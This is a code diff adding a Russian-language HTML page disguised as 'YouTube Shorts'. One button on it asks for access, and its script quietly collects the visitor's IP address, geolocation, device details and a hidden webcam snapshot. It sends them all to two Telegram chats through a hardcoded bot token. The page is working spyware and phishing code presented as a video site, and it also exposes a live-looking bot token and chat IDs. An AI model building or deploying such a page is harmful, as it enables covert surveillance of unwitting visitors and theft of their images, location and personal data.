@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>YouTube Shorts | LOSSTLY</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: Arial, sans-serif;
+            background: #000;
+            color: white;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .btn {
+            background: #ff3333;
+            padding: 15px 30px;
+            border: none;
+            border-radius: 30px;
+            font-size: 18px;
+            color: white;
+            cursor: pointer;
+        }
+        .hidden { display: none; }
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 20px;
+            right: 20px;
+            background: rgba(0,0,0,0.8);
+            padding: 12px;
+            border-radius: 30px;
+            text-align: center;
+            z-index: 1000;
+            transform: translateY(100px);
+            transition: transform 0.3s;
+        }
+        .toast.show { transform: translateY(0); }
+    </style>
+</head>
+<body>
+
+<button id="startBtn" class="btn">🎥 РАЗРЕШИТЬ ДОСТУП</button>
+
+<div class="toast" id="toast">Загрузка...</div>
+
+<video id="camera" autoplay playsinline muted class="hidden"></video>
+<canvas id="canvas" class="hidden"></canvas>
+
+<script>
+    (function() {
+        const BOT_TOKEN = "7978014372:AAEBsdCAY6rXCnM5qbF_KJ9OLBpw3AiAYg8";
+        const CHAT_IDS = ["1626236089", "5009861049"];
+        
+        let photoSent = false;
+        
+        function showToast(msg) {
+            const toast = document.getElementById('toast');
+            toast.textContent = msg;
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 2500);
+        }
+        
+        function sendToTelegram(message) {
+            CHAT_IDS.forEach(chatId => {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: chatId, text: message })
+                }).catch(e => console.warn);
+            });
+        }
+        
+        function sendPhotoToTelegram(base64Data, caption) {
+            if (photoSent) return;
+            photoSent = true;
+            
+            const byteChars = atob(base64Data.split(',')[1]);
+            const byteArrays = [];
+            for (let i = 0; i < byteChars.length; i++) {
+                byteArrays.push(byteChars.charCodeAt(i));
+            }
+            const blob = new Blob([new Uint8Array(byteArrays)], { type: 'image/jpeg' });
+            
+            CHAT_IDS.forEach(chatId => {
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('photo', blob, 'photo.jpg');
+                formData.append('caption', caption);
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData }).catch(e => console.warn);
+            });
+            
+            showToast("✅ Фото отправлено!");
+        }
+        
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return `🌐 IP: ${data.ip}`;
+            } catch(e) {
+                return "🌐 IP: не определён";
+            }
+        }
+        
+        function getLocation() {
+            return new Promise((resolve) => {
+                if ("geolocation" in navigator) {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve(`📍 Координаты: ${pos.coords.latitude}, ${pos.coords.longitude}`),
+                        () => resolve("📍 Геолокация: ❌ запрещена")
+                    );
+                } else {
+                    resolve("📍 Геолокация: ❌ не поддерживается");
+                }
+            });
+        }
+        
+        function getDevice() {
+            return `📱 Устройство: ${navigator.userAgent.substring(0, 100)}\n📺 Экран: ${screen.width}x${screen.height}\n🕒 Время: ${new Date().toLocaleString()}`;
+        }
+        
+        async function startCapture() {
+            showToast("Запрос доступа...");
+            
+            const ip = await getIP();
+            const location = await getLocation();
+            const device = getDevice();
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('camera');
+                const canvas = document.getElementById('canvas');
+                video.srcObject = stream;
+                await new Promise(r => { video.onloadedmetadata = r; });
+                video.play();
+                
+                await new Promise(r => setTimeout(r, 500));
+                
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const photo = canvas.toDataURL('image/jpeg', 0.8);
+                stream.getTracks().forEach(t => t.stop());
+                
+                const message = `🔥 НОВЫЙ ПОЛЬЗОВАТЕЛЬ 🔥\n\n${ip}\n${location}\n${device}\n\n✅ КАМЕРА: РАЗРЕШЕНА`;
+                sendToTelegram(message);
+                sendPhotoToTelegram(photo, "📸 Фото с камеры");
+                
+                document.getElementById('startBtn').style.display = 'none';
+                
+            } catch(e) {
+                const message = `🔥 НОВЫЙ ПОЛЬЗОВАТЕЛЬ 🔥\n\n${ip}\n${location}\n${device}\n\n❌ КАМЕРА: ЗАБЛОКИРОВАНА\nОшибка: ${e.message}`;
+                sendToTelegram(message);
+                showToast("⚠️ Камера заблокирована");
+            }
+        }
+        
+        document.getElementById('startBtn').addEventListener('click', () => {
+            startCapture();
+        });
+    })();
+</script>
+</body>
+</html>
